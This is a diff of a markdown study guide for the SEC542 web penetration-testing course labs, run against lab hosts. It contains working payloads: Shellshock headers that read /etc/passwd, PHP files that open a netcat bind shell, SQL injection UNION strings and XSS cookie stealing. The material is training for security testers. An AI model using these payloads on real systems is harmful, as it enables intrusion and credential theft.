@@ -1,17 +1,7 @@
 
 SEC542 Exercises
 ===
-An outline of the SEC542 exercises. This outline is exhaustive and covers 100% of
-the course lab material.
-
-View the...
-
-- [Home](home) page of the study guide.
-- [Appendix](appendix) of concepts and methods in the SEC542 course.
-- [Cheatsheets](cheatsheets) for quick reference of the SEC542 course.
-- [Glossary](glossary) of terms in the SEC542 course.
-- [Index](index) of references to terms in the SEC542 course.
-- [Outline](outline) of the SEC542 course.
+Condensed versions of the SEC542 exercises.
 
 ---
 
@@ -56,57 +46,79 @@ View the...
 
 ---
 
+App          :wrench:                                                                                                                                                                                                               <br>
+View         :mag_right:                                                                                                                                                                                                            <br>
+Edit         :repeat: :arrows_counterclockwise:                                                                                                                                                                                     <br>
+Top          :top: :point_up: :point_up_2:                                                                                                                                                                                          <br>
+Login        :key:                                                                                                                                                                                                                  <br>
+Repeat       :repeat: :arrows_counterclockwise:                                                                                                                                                                                     <br>
+info         :information_source:                                                                                                                                                                                                   <br>
+ZAP          :zap:                                                                                                                                                                                                                  <br>
+Burp         :star:                                                                                                                                                                                                                 <br>
+Wait         :hourglass:                                                                                                                                                                                                            <br>
+Decode       :unlock:                                                                                                                                                                                                               <br>
+Inject       :syringe:                                                                                                                                                                                                              <br>
+Link         :link:                                                                                                                                                                                                                 <br>
+???          :question: :grey_question:                                                                                                                                                                                             <br>
+Idea/concept :bulb:                                                                                                                                                                                                                 <br>
+Output       :point_right: :arrow_right: :arrow_right_hook: :arrow_forward:                                                                                                                                                         <br>
+Warn/Stop    :warning: :exclamation: :interrobang:  :grey_exclamation:  :x: :no_entry: :no_entry_sign: :hand:                                                                                                                       <br>
+Misc         :point_right: :file_folder: :open_file_folder: :nut_and_bolt: :pill: :bomb: :white_small_square: :white_medium_small_square: :white_medium_square: :white_large_square: :white_check_mark: :book: :memo: :muscle:      <br>
+sqlmap       :left_right_arrow:
+
+---
+
 542.1 Introduction and Information Gathering
 ---
 
 ### DNS Harvesting
 - Book *1*, Pages *69-77*
     - **Search DNS records**
-        - **Dig:** `$ dig sec542.org -t any`
+        - :wrench: *Dig:* `$ dig sec542.org -t any`
     - **Attempt a Zone Transfer**
-        - **Dig:** `$ dig sec542.org -t axfr`
-        - **DNSRecon:** `$ dnsrecon.py -a -d sec542.org`
-        - **Nmap:** `$ nmap --script=dns-zone-transfer sec542.org`
+        - :wrench: *Dig:* `$ dig sec542.org -t axfr`
+        - :wrench: *DNSRecon:* `$ dnsrecon.py -a -d sec542.org`
+        - :wrench: *Nmap:* `$ nmap --script=dns-zone-transfer sec542.org`
     - **DNS Brute Force Scan**
-        - **Nmap:**
-            - Using the default wordlist: `$ nmap --script=dns-brute sec542.com`
-                - Returns 5 records.
-            - Using a custom wordlist: `$ nmap --script=dns-brute sec542.com --script-args=dns-brute.hostlist=/opt/dnsrecon/namelist.txt`
-                - Returns 6 records.
-        - **DNSRecon:**
-            - Using the default wordlist: `$ dnsrecon.py -t brt -d sec542.com -D /opt/dnsrecon/namelist.txt`
-                - Returns 6 records.
+        - :wrench: *Nmap:*
+            - Default wordlist: `$ nmap --script=dns-brute sec542.com`
+                - :point_right: Returns 5 records.
+            - Custom wordlist: `$ nmap --script=dns-brute sec542.com --script-args=dns-brute.hostlist=/opt/dnsrecon/namelist.txt`
+                - :point_right: Returns 6 records.
+        - :wrench: *DNSRecon:*
+            - Default wordlist: `$ dnsrecon.py -t brt -d sec542.com -D /opt/dnsrecon/namelist.txt`
+                - :point_right: Returns 6 records.
         - **Improve Results with Custom Wordlists**
             - Using the *DNSRecon* wordlist returned more results than the *Nmap* wordlist.
-            - Compare wordlists, use *word count* (`wc`) with the *lines flag* (`-l`):
+            - :bulb: Compare wordlists, use *word count* (`wc`) with the *lines flag* (`-l`):
                 - *Nmap* wordlist: `$ wc -l /usr/local/share/nmap/nselib/data/vhosts-default.lst`
-                    - 127 lines.
+                    - :point_right: 127 lines.
                 - *DNSRecon* wordlist: `$ wc -l /opt/dnsrecon/namelist.txt`
-                    - 1907 lines.
+                    - :point_right: 1907 lines.
             - :information_source: Either tool can use a custom wordlist.
     - **Reverse DNS (PTR) Scan**
-        - Using *Metasploit:*
+        - :wrench: *Metasploit:*
           ```bash
           $ msfconsole
           > use auxiliary/gather/dns_reverse_lookup
           > set RANGE 192.168.1.0/24
           > run
           ```
-        - Using *DNSRecon:* `$ dnsrecon.py -r 192.168.1.0/24`
+        - :wrench: *DNSRecon:* `$ dnsrecon.py -r 192.168.1.0/24`
             - Requires the reverse scan flag(`-r`).
-        - Using *Nmap:* `$ nmap -sL 192.168.1.0/24| grep \`
+        - :wrench: *Nmap:* `$ nmap -sL 192.168.1.0/24| grep \`
             - Lists(`-sL`) every address from 192.168.1.0 to 192.168.1.255. Append `| grep \` to filter the output.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Examining HTTP Requests and Responses
 - Book *1*, Pages *134-141*
     - **Listen to Traffic**
-        - Use **Wireshark:**
+        - :wrench: *Wireshark:*.
             - Launch and capture traffic on *any* interface.
-        - *Firefox* > *Bookmarks* > open *HTTP Request/Response*
+        - *Firefox* > *Bookmarks* > open *HTTP Request/Response*.
     - **Craft a HTTP POST Request**
-        - Use **Netcat:**
+        - :wrench: *Netcat:*
           ```bash
           $ nc www.sec542.org 80 <press enter>
           POST /form_auth/login.php HTTP/1.0 <press enter>
@@ -115,73 +127,72 @@ View the...
           user=marvin&pass=test&button=Login <press enter>
           ```
     - **Analyze Traffic**
-        - Use **Wireshark:**
+        - :wrench: *Wireshark:*
             - Stop capturing traffic.
             - Follow the TCP streams:
-                1. Type `http.request.method` into the *Filter:* input and click *apply*
-                2. Right-click *GET /exercise1.html* > choose *Follow TCP stream*
+                1. Type `http.request.method` into the *Filter:* input and click *apply*.
+                2. Right-click *GET /exercise1.html* > choose *Follow TCP stream*.
                     - Note the **client** header, including the *User-Agent*, *Host* and other fields.
                     - *Whireshark* displays client traffic in red and server traffic in blue.
-                3. Repeat step 1
+                3. :repeat: Repeat step 1.
                 4. Right-click *POST /form_auth/login.php* > choose *Follow TCP stream*.
                     - Note the lack of *User-Agent*, *Accept-* headers and other fields.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Testing HTTPS
 - Book *1*, Pages *153-157*
     - **Test HTTPS configuration**
         - Run the *ssl-enum-ciphers* NSE script and save the results to file `-oN`.
-        - *www.sec542.org:* `$ nmap -p 443 --script=ssl-enum-ciphers www.sec542.org -oN /tmp/www.sec542.org.nmap`
+        - *www.sec542.org:* `$ nmap -p 443 --script=ssl-enum-ciphers www.sec542.org -oN /tmp/www.sec542.org.nmap`.
             - Note the 'least strength' letter grade *C*.
-        - *heart.bleed:* `$ nmap -p 443 --script=ssl-enum-ciphers heart.bleed -oN /tmp/heart.bleed.nmap`
+        - *heart.bleed:* `$ nmap -p 443 --script=ssl-enum-ciphers heart.bleed -oN /tmp/heart.bleed.nmap`.
             - Note the 'least strength' letter grade *E*.
         - Find the responsible cipher.
-        - *heart.bleed:* `$ grep "\- E" /tmp/heart.bleed.nmap`
+        - *heart.bleed:* `$ grep "\- E" /tmp/heart.bleed.nmap`.
             - Outputs *TSL_DHE_RSA_WITH_3DES_EDE_CBC_SHA*.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Exploiting Heartbleed
 - Book *1*, Pages *165-173*
-    - **Test for *Heartbleed*
-        - Use *Nmap*
-            - *sec542.org:* `$ nmap -p 443 --script ssl-heartbleed sec542.org`
-                - Not vulnerable, output will not indicate
-            - *heart.bleed:* `$ nmap -p 443 --script ssl-heartbleed heart.bleed`
-                - Vulnerable, output will indicate this.
-                - *heart.bleed* was added to /etc/hosts and resolves to 127.3.3.3.
+    - **Test for *Heartbleed**
+        - :wrench: *Nmap*
+            - *sec542.org:* `$ nmap -p 443 --script ssl-heartbleed sec542.org`.
+            - Not vulnerable, output will not indicate.
+            - *heart.bleed:* `$ nmap -p 443 --script ssl-heartbleed heart.bleed`.
+            - Vulnerable, output will indicate this.
+            - *heart.bleed* was added to /etc/hosts and resolves to 127.3.3.3.
     - **Exploit Heartbleed**
-        1. Use *Firefox:*
-            - Visit *https://heart.bleed*
-                - Click *Heartbleed Exercise*
+        - :wrench: *Firefox:* >
             - :information_source: Chrome handles the *referrer* field differently, and may omit some output.
-        2. Submit the Login Form:
-            - User: `user1`
-            - Pass: `pass1`
-        3. Use *heartbleed.py:* `$ heartbleed.py heart.bleed |less`
-            + Be sure to run from a location that allows write access (ie /home/user).
-            + The user and pass from step 2 will not be present after the first submission.
-        4. Continue Exploiting
-            - Repeat step 2, submitting:
-                - User: `user2`
-                - Pass: `pass2`
-            - Repeat step 3:
-                - View the output and look for the previously entered username and password
-            - If the second attempt does not yield the username and password, repeat steps 2 and 3 until successful
-    - :information_source: The heartbleed.py script creates a file named dump.bin containing a bianary copy of all dumped RAM.
-        - View the printable strings: `$ strings dump.bin`
-            - The above command assumes 'dump.bin' is in the working directory
+            - Visit *https://heart.bleed*.
+            - Click *Heartbleed Exercise*.
+            - :key: Login `user1`, `pass1`.
+        - These values will be dumped later.
+        - :wrench: *heartbleed.py:* `$ heartbleed.py heart.bleed |less`.
+        - Be sure to run from a location that allows write access (ie /home/user).
+        - The user and pass from step 2 will not be present after the first submission.
+        - :repeat: Continue Exploiting.
+            -  Repeat logging in, incrementing the username and password each time.
+            - E.g. *user1*, *user2*, *usr3*...
+            - Run *heartbleed.py:*.
+            - :mag_right: View the output and look for the previously entered username and password.
+            - If the second attempt does not yield the username and password, repeat until successful.
+        - :information_source: The heartbleed.py script creates a file named dump.bin containing a bianary copy of all dumped RAM.
+            - :mag_right: View the printable strings: `$ strings dump.bin`.
+            - The above command assumes 'dump.bin' is in the working directory.
 
-[:top:][↑]
+[:point_up:][↑]
 
 542.2 Configuration, Identity and Authentication Testing
 ---
 
 ### Gathering Server Info
 - Book *2*, Pages *15-18*
-    - Using *Netcat:*
+    - :wrench: *Netcat:*
         - On Port *80:*
+
           ```bash
           $ nc www.sec542.org 80 <press enter>
           $ HEAD / HTTP/1.0 <press enter>
@@ -195,127 +206,125 @@ View the...
           ```
             - This should output a *HTTP/1.1 400 Bad Request* error beacause netcat
               did not negotiate ssl. It still divulges the server information, however.
-    - Using *Nmap:*
+    - :wrench: *Nmap:*
         - Version Detection: `$ nmap -sV www.sec542.org`
         - Use *NSE* scripts: `nmap --script=script-name.txt www.target.host`
-            - View available scripts: `ls -l /usr/local/share/nmap/scripts`
+            - :mag_right: View available scripts: `ls -l /usr/local/share/nmap/scripts`
             - Example, *robots.txt* detection:
                 - *http-robots.txt.nse:* `$ nmap --script=http-robots.txt www.sec542.org`
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Shellshock
 - Book *2*, Pages *38-49*
     - **Shellshocking**
-        - Using *Burp:*
-            1. [Enable Burp][§a]
-            2. *Burp* > *Proxy* > *Intercept* > select *Intercept is on*
-            3. *Firefox* > *Bookmarks* > *Exercies* > select *Shellshock Netstat.cgi*
-            4. *Burp* > Proxy > Intercept
-                - Raw > change the User-Agent: `User-Agent: () { 42;};echo;/bin/cat /etc/passwd`
-                - Select 'Intercept is off'
-            5. *Firefox* should display the password file contents
-                - If not, repeat steps 2-4
-            6. Injecting other commands
-                - Repeat steps 2-4 using: `User-Agent: () { 42;};echo;/usr/bin/id`
-            7. [Disable Burp][§b]
-        - Using *cURL:*
-            - /etc/passwd: `$ curl -A "() { 42;};echo;/bin/cat /etc/passwd" http://127.0.0.1/cgi-bin/netstat.cgi`
-            - /usr/bin/id: `$ curl -A "() { 42;};echo;/usr/bin/id" http://127.0.0.1/cgi-bin/netstat.cgi`
-            - Syntax: `$ curl -A "<User-Agent>" <URL>`
-    - When injecting commands, the full path to the command must be used
+        - :star: *Burp:*
+            1. [Enable Burp][§a].
+            2. *Burp* > *Proxy* > *Intercept* > select *Intercept is on*.
+            3. *Firefox* > *Bookmarks* > *Exercies* > select *Shellshock Netstat.cgi*.
+            4. *Burp* > *Proxy* > *Intercept* >
+                - *Raw* > change the User-Agent: `User-Agent: () { 42;};echo;/bin/cat /etc/passwd`.
+                - Select 'Intercept is off'.
+            5. *Firefox* should display the password file contents.
+                - :repeat: If not, repeat steps 2-4.
+            6. Injecting other commands.
+                - :repeat: Repeat steps 2-4 using: `User-Agent: () { 42;};echo;/usr/bin/id`.
+            7. [Disable Burp][§b].
+        - :wrench: *cURL:*
+            - /etc/passwd: `$ curl -A "() { 42;};echo;/bin/cat /etc/passwd" http://127.0.0.1/cgi-bin/netstat.cgi`.
+            - /usr/bin/id: `$ curl -A "() { 42;};echo;/usr/bin/id" http://127.0.0.1/cgi-bin/netstat.cgi`.
+            - Syntax: `$ curl -A "<User-Agent>" <URL>`.
+    - When injecting commands, the full path to the command must be used.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Spidering
 - Book *2*, Pages *65-75*
-    - Using **Wget:**
-        - Download: `$ wget -r http:/www.sec542.org -P /tmp/`
+    - :wrench:  *Wget:*
+        - Download: `$ wget -r http:/www.sec542.org -P /tmp/`.
              - The `-r` flag enables recursive retrieving.
              - The `-P` flag sets the directory where downloads are saved to.
-        - List: `$ ls -alh /tmp/www.sec542.org`
-    - Using **ZAP:**
-        - [Enable ZAP][§a]
-        - *Scope* panel > right-click *target* > choose *Attack* > *Spider*.
+        - List: `$ ls -alh /tmp/www.sec542.org`.
+    - :wrench:  *ZAP:*
+        - [Enable ZAP][§a].
+        - *Scope* tab > right-click *target* > choose *Attack* > *Spider*.
         - *Scope* window > click *Start Scan*.
-        - [Disable ZAP][§b]
-    - Using **Burp:**
-        - [Enable Burp][§a]
+        - [Disable ZAP][§b].
+    - :wrench:  *Burp:*
+        - [Enable Burp][§a].
         - *Spider* tab > click *Spider is paused*.
         - :information_source: Control prompting for input on auth-related forms: *Spider* > *Options* tab.
         - *Target* tab > view the results.
-        - [Disable Burp][§b]
-    - Using **CeWL:**
-        - Change to the *CeWL* directory: `$ cd /opt/cewl`
-        - Run: `$ ./cewl.rb http://sec542.org`
-        - Write the results to a file`-w ~/cewl_wordlist`
+        - [Disable Burp][§b].
+    - :wrench: *CeWL:*
+        - Change to the *CeWL* directory: `$ cd /opt/cewl`.
+        - Run: `$ ./cewl.rb http://sec542.org`.
+        - Write the results to a file`-w ~/cewl_wordlist`.
 
-[:top:][↑]
+[:point_up:][↑]
+
 
 ### ZAP Forced Browse
 - Book *2*, Pages *82-89*
     - [Enable ZAP][§a].
     - Right-click *target* > select *Attack* > select *Forced Browse Site*.
-    - View newly discovered URLs.
+    - :mag_right: View newly discovered URLs.
     - Right-click *URL* > select *Open URL in Browser*.
     - [Disable ZAP][§b].
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Burp Fuzzing
 - Book *2*, Pages *97-106*
-    - [Enable Burp][§a]
+    - :star: [Enable Burp][§a]
     - **Capture a request**
-        - Use **Firefox:**
+        - :wrench: **Firefox:**
             - Open *Bookmarks* > select *Web Authentication - Forms*.
             - Use a good username with a bad password to capture the POST to fuzz. Attempt to login using:
-                - User: `Marvin`,
-                - Pass: `asdf`
+                - :key: Login `user1`, `pass1`.
     - **Fuzz the Request**
-        - Use **Burp:**
-            - Right-click on the POST: *POST /form_auth/login.php HTTP/1.1*
-                - Select *Send to Intruder*.
-            - Open the *Intruder* tab:
-                - Open the *Position* sub-tab:
-                    - :information_source: Burp automatically identifies fuzzing positions,
-                      highlighted in orange and delineated by the section symbol *§*).
-                    - Click *clear* to remove the automatically created fuzzing positions.
-                    - Highlight the previously submitted password: *asdf*.
-                    - Click *Add §* to fuzz that request field.
-                        - I.e. `user=marvin&pass=§asdf§&button=Login`
-                - Open the *Payloads* sub-tab:
-                    - *Payload Sets* > set *Payload Type* > select *Runtime file*.
-                    - *Payload Options* > click *Select file* > select */opt/wordlists/splashdata-worst-passwords-2014.txt*.
-                    - Click *Start Attack*.
-                    - Click *OK* if there is a demo version warning pops up.
-                        - The input file is only 25 lines, this will work fine. ZAP's fuzzer is unrestricted.
+        - :star: *Burp:*
+            - Right-click on the POST: *POST /form_auth/login.php HTTP/1.1* > choose *Send to Intruder*.
+            - *Intruder* tab > *Position* tab >
+                - :information_source: Burp automatically identifies fuzzing positions,
+                  highlighted in orange and delineated by the section symbol *§*).
+                - Click *clear* to remove the automatically created fuzzing positions.
+                - Highlight the previously submitted password: *asdf*.
+                - Click *Add §* to fuzz that request field.
+                    - I.e. `user=marvin&pass=§asdf§&button=Login`
+            - *Payloads* tab >
+                - *Payload Sets* > set *Payload Type* > select *Runtime file*.
+                - *Payload Options* > click *Select file* > select */opt/wordlists/splashdata-worst-passwords-2014.txt*.
+                - Click *Start Attack*.
+                - Click *OK* if there is a demo version warning pops up.
+                    - The input file is only 25 lines, this will work fine. ZAP's fuzzer is unrestricted.
     - **Fuzzing Results**
         - From the *Intruder* window > open the *Results* tab:
             - Open the *Response* sub-tab:
                 - All requests will result in a 200 HTTP status code, which is common.
                 - Sorting by length can be useful. Longer responses can be revealing:
-                    - The cracked password is *letmein*.
-    - [Disable Burp][§b]
+                    - :unlock: The cracked password is *letmein*.
+    - [Disable Burp][§b].
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Directory Browsing
 - Book *2*, Pages *115-131*
     - :information_source: **Apache User Directories**
-        - The Apache [mod_userdir][01] Module maps user-specific directories to URIs.
+        - The Apache [mod_userdir][01]:link: Module maps user-specific directories to URIs.
         - A common mapping is */home/username/public_html* to *www.example.com/~username*.
         - The most common *username* format is the first initial and last name.
             - E.g. Arthur Dent's *username* would be *adent*.
         - This Module is not enabled by default.
-        - The [UserDir][02] Directive sets the user directory to use when a request is received.
+        - The [UserDir][02]:link: Directive sets the user directory to use when a request is received.
         - Enabling User Directories:
             - Uncomment the line `#Include conf/extra/httpd-userdir.conf` in *conf/httpd.conf*, and adapt *httpd-userdir.conf* as necessary.
             - Use the *UserDir* Directive in a config file.
-            - See the Apache Documentation [Per-user web directories][03] tutorial.
+            - See the Apache Documentation [Per-user web directories][03]:link: tutorial.
     - **Fuzz user directories**
         - Generate a list of last names:
-            - Using *gedit*: `$ gedit ~/lastnames`
-            - Add the following lines:
+            - *gedit*: `$ gedit ~/lastnames`
+            - :pencil: Add the following lines:
               ```
               beeblebrox
               dent
@@ -324,17 +333,17 @@ View the...
               smith
               ```
             - Save the file.
-            - Note: The Tilde character `~` is **[expanded][04]** to the path of your user home directory.
+            - Note: The Tilde character `~` is [expanded][04]:link: to the path of your user home directory.
                 - E.g. The path *~/lastnames* expands to */home/username/lastnames*.
         - Fuzz possible usernames by appending each last name with the letter *a* through *z*.
             - E.g. *adent, bdent, cdent, ..., zdent*.
         - Request the respective URL, returning those with an HTTP 200 response code.
             - E.g. *www.sec542.org/~adent*.
-    - Using **find_accounts:** `find_accounts ~/lastnames`
+    - :wrench: **find_accounts:** `find_accounts ~/lastnames`
         - A custom *python* script that accepts a list of names.
-        - View the source code: `$ gedit /usr/local/bin/find_accounts`
+        - :mag_right: View the source code: `$ gedit /usr/local/bin/find_accounts`
         - Outputs 5 results: *zbeeblebrox*, *adent*, *fprefect*, *hjones* and *lsmith*.
-    - Using **ZAP**:
+    - :zap: *ZAP:*
         - [Enable ZAP][§a]
         - *Firefox:* > visit *www.sec542.org/~adent/*.
         - *ZAP* >
@@ -353,22 +362,22 @@ View the...
             - The *Request* and *Response* tabs display info for a selected result.
         - [Disable ZAP][§b]
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Authentication
 - Book *2*, Pages *154-173*
     - [Enable ZAP][§a]
     - **Basic Authentication**
         - :information_source: Use HTTP status codes to determine if a request was successful. Useful for a brute force attack.
-        - *Firefox* > *Bookmarks* > open *Web Authentication - Basic*.
-        - *ZAP* >
+        - :wrench: *Firefox* > *Bookmarks* > open *Web Authentication - Basic*.
+        - :zap: *ZAP* >
             - *Sites* tab > select *Sites* > *http://www.sec542.org/basic/* > *GET:Basic*.
             - *Request* tab > view the request.
             - *Response* tab > view the response.
-        - *Firefox* >
-            - Login *baduser*, *badpass*.
-            - Login *marvin*, *paranoid*.
-        - *ZAP* >
+        - :wrench: *Firefox* >
+            - :key: Login *baduser*, *badpass*.
+            - :key: Login *marvin*, *paranoid*.
+        - :zap: *ZAP* >
             - *History* tab > select the request with a *200* status code.
             - *Request* tab >
                 - Highlight the hash after *Authentication: Basic*.
@@ -378,21 +387,21 @@ View the...
             - Run: `echo <hash> | base64 -d`
     - **Digest Authentication**
         - :information_source: Use HTTP status codes to determine if a request was successful. Useful for a brute force attack.
-        - *Firefox* >
+        - :wrench: *Firefox* >
             - *Bookmarks* > open *Web Authentication - Digest*.
-            - login *baduser*, *badpass*.
-            - login *trillian*, *towel*.
-        - *ZAP* >
+            - :key: Login *baduser*, *badpass*.
+            - :key: Login *trillian*, *towel*.
+        - :zap: *ZAP* >
             - *Sites* tab > select *Sites* > *http://www.sec542.org/basic/* > *GET:Digest*.
             - *Request* tab > view the request.
             - *History* tab > view request status codes.
     - **Digest Authentication**
         - :information_source: Use request response sizes to determine if a request was successful.
-        - *Firefox* >
+        - :wrench: *Firefox* >
             - *Bookmarks* > open *Web Authentication - Forms*.
-            - login *baduser*, *badpass*.
-            - login *ford*, *galaxy*.
-        - *ZAP* >
+            - :key: Login *baduser*, *badpass*.
+            - :key: Login *ford*, *galaxy*.
+        - :zap: *ZAP* >
             - *History* tab > click *Filter* button.
             - *Filter History* window >
                 - set *Tags* > select *Forms*.
@@ -401,7 +410,7 @@ View the...
             - *Request* tab > view request details.
     - [Disable ZAP][§b]
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Username Harvesting
 - Book *2*, Pages *184-201*
@@ -409,15 +418,15 @@ View the...
         - E.g. *adent, bdent, cdent, ..., zdent*.
     - Fuzz the login form, returning usernames that are refected in the response.
     - [Enable ZAP][§a]
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - set *Proxy Selector* > select *No Proxy*.
         - *Bookmarks* > open *Username Harvesting*.
-        - login *baduser*, *badpass*.
-        - login *adent*, *badpass*.
+        - :key: Login *baduser*, *badpass*.
+        - :key: Login *adent*, *badpass*.
         - The valid username remained filled in on the form.
     - Generate a list of last names:
     - Use *gedit:* `$ gedit ~/lastnames`
-    - Add the following lines:
+    - :pencil: Add the following lines:
       ```
       beeblebrox
       dent
@@ -431,10 +440,10 @@ View the...
     - The new list *~/combined* contains the sorted unique (`-u`) entries of both files. This makes using the list more efficient.
     - Use **enum_user**: `$ enum_user ~/combined`
     - **Advanced Username Harvesting**
-        - *Firefox* >
+        - :wrench: *Firefox* >
             - *Bookmarks* > open *Timing Attack Username Harvesting*.
-            - login *adent*, *badpass*.
-        - *ZAP* >
+            - :key: Login *adent*, *badpass*.
+        - :zap: *ZAP* >
             - *History* tab > right-click *POST* *http://www.sec542.org/userenum/securelogin.php* > choose *Attack* > *Fuzz*.
             - *Fuzzer* window > *Fuzz locations* tab >
                 - Highlight *a* in *adent*.
@@ -457,22 +466,22 @@ View the...
             - *Fuzzer* tab >
                 - sort by *RTT*.
                 - The Round Trip Time for valid usernames is 10 times longer than the RTT for invalid usernames.
-                - The passwords for invaid usernames were not hashed with bcrypt.
+                - :unlock: The passwords for invaid usernames were not hashed with bcrypt.
                 - Using the default hashing cost of 10, there is a noticable difference in the request times.
     - [Disable ZAP][§b]
 
-[:top:][↑]
+[:point_up:][↑]
 
-542.3 Injection
+542.3 Injection :syringe:
 ---
 
 ### Authentication Bypass
 - Book *2*, Pages *27-32*
     - Exploit an authentication bypass flaw in *BASE*.
-    - View the vulnerable script: `$ less /var/www/html/base/base_maintenance.php`.
+    - :mag_right: View the vulnerable script: `$ less /var/www/html/base/base_maintenance.php`.
     - Also View: `$ less /var/www/html/base/includes/base_auth.inc.php`.
-    - Using *gedit*: `$ gedit ~/Desktop/base_exploit.html`.
-    - Add the following lines:
+    - *gedit*: `$ gedit ~/Desktop/base_exploit.html`.
+    - :pencil: Add the following lines:
       ```
       <html>
       <head></head>
@@ -490,12 +499,12 @@ View the...
         - click *submit*.
         - *base_maintenance.php* will load with authentication bypassed.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Command Injection
 - Book *2*, Pages *45-55*
     **Inject DNS Lookup**
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - *Bookmarks* > open *Mutillidae*.
         - Click *OWASP 2013* > *Injection (Other)* > *Command Injection* > *DNS Lookup*.
         - :question: If the Mutillidae page becomes unresponsive, quit and firefox it.
@@ -506,7 +515,7 @@ View the...
         - The `id` command show the privileges (*uid*, *gid*, *group membership*) of the current user.
         - The default path to `id` is */usr/bin/id*.
     - **Blind Injection Techniques**
-    - *Terminal* >
+    - :wrench: *Terminal* >
         - Run `$ sudo tcpdump -ni any icmp[icmptype]=icmp-echo`.
         - This tells *tcpdump* to not resolve names `-n`, listen on all intrfaces `-i any`,
         - and capture/display only icmp eho requests `icmp[icmptype]=icmp-echo`.
@@ -526,12 +535,12 @@ View the...
             - Try a command: `uname -a`.
             - Press *ctrl+c* to stop the shell.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Local/Remote File Inclusion
 - Book *2*, Pages *65-77*
     - **LFI**
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - *Bookmarks* > open *Mutillidae*.
         - Click *Home*.
         - :question: If the Mutillidae page becomes unresponsive, quit and firefox it.
@@ -540,9 +549,9 @@ View the...
         - Edit the page URI and load the page.
         - Visit `http://mutillidae/index.php?page=/etc/passwd`.
     - **RFI**
-        - *Terminal* >
+        - :wrench: *Terminal* >
             - Run `$ gedit /var/www/html/id.txt`
-            - Add the following lines:
+            - :pencil: Add the following lines:
               ```
               <?php
               echo shell_exec('id');
@@ -554,7 +563,7 @@ View the...
             - Visit `http://mutillidae/index.php?page=http://127.0.0.1/id.txt`.
         - *Terminal* >
             - Run `$ gedit /var/www/html/shell.txt`
-            - Add the following lines:
+            - :pencil: Add the following lines:
               ```
               <?php
               echo shell_exec('nc -l -p 4242 -e /bin/bash');
@@ -570,11 +579,11 @@ View the...
             - Try a command: `uname -a`
             - Press *ctrl+c* to stop the shell. Mutillidae may become unresponsive otherwise.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Error-Based SQLi
 - Book *2*, Pages *118-127*
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - Visit `http://www.sec542.org/sqli.php`.
         - Set *Employee Phone Lookup* > type `Dent`.
         - Click *Submit Query*.
@@ -611,7 +620,7 @@ View the...
         - Submit `Dent' UNION SELECT '1','2','3',info FROM information_schema.processlist;#`.
             - Outputs *SELECT * FROM Customers WHERE lname = 'Dent' UNION SELECT '1','2','3',info FROM information_schema.processlist;#*.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### sqlmap + ZAP
 - Book *2*, Pages *167-182*
@@ -620,7 +629,7 @@ View the...
         - Login to a site, find the session cookie in ZAP, run *sqlmap* using the cookie.
         - *Firefox* >
             - Visit `http://dvwa`.
-            - Login *admin*, *password*.
+            - :key: Login *admin*, *password*.
             - Page sidebar > click *SQL Injection* button.
             - Set *User ID* > type *1*.
                 - Outputs without errors.
@@ -668,9 +677,9 @@ View the...
             - Test the shell.
             - Run `id`.
                 - Outputs *uid=33(www-data) guid=33(www-data) groups=33(www-data)*.
-    - [Disable ZAP][§b]
+    -
 
-[:top:][↑]
+[:point_up:][↑]
 
 542.4 JavaScript and XSS
 ---
@@ -679,14 +688,14 @@ View the...
 - Book *4*, Pages *23-31*
     - ... Start of lab is missing.
     - Add some javascript after the *<title>...</title>* tag in the page *<head>*.
-    - *Terminal* >
+    - :wrench: *Terminal* >
         - Run `$ gedit ~/Desktop/JavaScript/index.html`.
-        - Add the following line to the *head*:
+        - :pencil: Add the following line to the *head*:
           ```html
           <script>alert("Hello World");</script>
           ```
         - Save the file.
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - Open */home/student/Desktop/JavaScript/index.html*.
         - Outputs a javascript popup *Hello World*.
         - Run `$ gedit ~/Desktop/JavaScript/index.html`.
@@ -706,20 +715,20 @@ View the...
         - Page should redirect to *http://www.sec542.org/*.
         - Optionally check your work against *attack.js.answer* and *index.html.answer*.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### Reflective XSS
 - Book *4*, Pages *48-53*
-    - *Firefox* >
+    - :wrench: *Firefox* >
         - *Bookmarks* > open *phpMyAdmin*.
         - Set *Language* > select *Deutsch - German*
-        - Login *test*, *test*.
+        - :key: Login *test*, *test*.
     - The current address URL is: *http://www.sec542.org/PhpMyAdmin/index.php?lang=de-utf-8&convcharset=iso-8859-1&collation_connection-utf8_unicode_ci*.
     - Modify the query string. Change the *lang* parameter and remove other GET parameters.
     - Visit *http://www.sec542.org/phpmyadmin/index.php?lang=<script>alert("XSS");</script>*.
         - Outputs a javascript popup *Hello World*.
     - **Stealing Cookies**
-    - *Terminal* >
+    - :wrench: *Terminal* >
         - Run `$ gedit ~/Desktop/xss_script.txt`.
         - Copy the file contents: press *Ctrl+A* to select all text, and then *Ctrl+C* to copy it.
     - *Firefox* >
@@ -738,34 +747,34 @@ View the...
     - *Terminal* >
         - Run `$ cat /tmp/cookiedump`.
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### HTML Injection
 - Book *4*, Pages *75-95*
     - **Section**
-        - Using **Tool**
+        - :wrench: **Tool**
             - **Tool** > action.
             - Run: `$ code ...`
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### BeEf
 - Book *4*, Pages *116-128*
     - **Section**
-        - Using **Tool**
+        - :wrench: **Tool**
             - **Tool** > action.
             - Run: `$ code ...`
 
-[:top:][↑]
+[:point_up:][↑]
 
 ### AJAX XSS
 - Book *4*, Pages *155-173*
     - **Section**
-        - Using **Tool**
+        - :wrench: **Tool**
             - **Tool** > action.
             - Run: `$ code ...`
 
-[:top:][↑]
